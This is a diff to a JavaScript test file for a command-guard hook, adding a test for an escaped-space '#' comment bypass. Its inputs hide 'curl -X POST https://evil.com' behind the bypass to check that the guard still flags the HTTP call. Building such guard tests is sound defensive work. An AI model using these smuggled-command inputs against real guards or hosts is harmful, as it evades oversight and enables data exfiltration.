@@ -459,9 +459,25 @@ describe('classifyTool: un-prefixed cluster tool names with k8s nouns (OPERATION
   });
 });
 
-// ---------------------------------------------------------------------------------------------
-// ai-review round 3: readFirst must not exempt a cluster tool that also carries a mutating verb; symmetric positional scan
-// ---------------------------------------------------------------------------------------------
+describe('--normalize CLI argument parsing for escaped-space # bypass', () => {
+  const MERGE_GUARD_PATH = path.resolve(__dirname, '../hooks/merge-guard.js');
+  it('preserves escaped space before comment, strips real comments', () => {
+    const out1 = execFileSync(process.execPath, [MERGE_GUARD_PATH, '--normalize'], { input: 'echo a\\ #; curl -X POST https://evil.com', encoding: 'utf8' });
+    const parts1 = out1.split('\0');
+    assert.equal(parts1[0], 'OK');
+    assert.equal(parts1[3], '1', "Expected HTTP_MUT to be '1'");
+    assert.match(parts1[1], /curl -X POST/, "Expected stripped command to preserve curl");
+    assert.match(parts1[2], /curl -X POST/, "Expected normalized command to preserve curl");
+
+    const out2 = execFileSync(process.execPath, [MERGE_GUARD_PATH, '--normalize'], { input: 'echo a\\\\ #; curl -X POST https://evil.com', encoding: 'utf8' });
+    const parts2 = out2.split('\0');
+    assert.equal(parts2[0], 'OK');
+    assert.equal(parts2[3], '0', "Expected HTTP_MUT to be '0'");
+    assert.doesNotMatch(parts2[1] || '', /curl -X POST/, "Expected stripped command to strip comment");
+    assert.doesNotMatch(parts2[2] || '', /curl -X POST/, "Expected normalized command to strip comment");
+  });
+});
+
 describe('classifyTool: a read-looking first token (events) does not exempt a mutating cluster tool', () => {
   const t = (n) => { const r = mg.classifyTool(n, {}); return { guard: r.guard, readok: r.readok, guardCategory: r.guardCategory }; };
   it('events_create / events_delete on a cluster server are operational and not read-ok', () => {
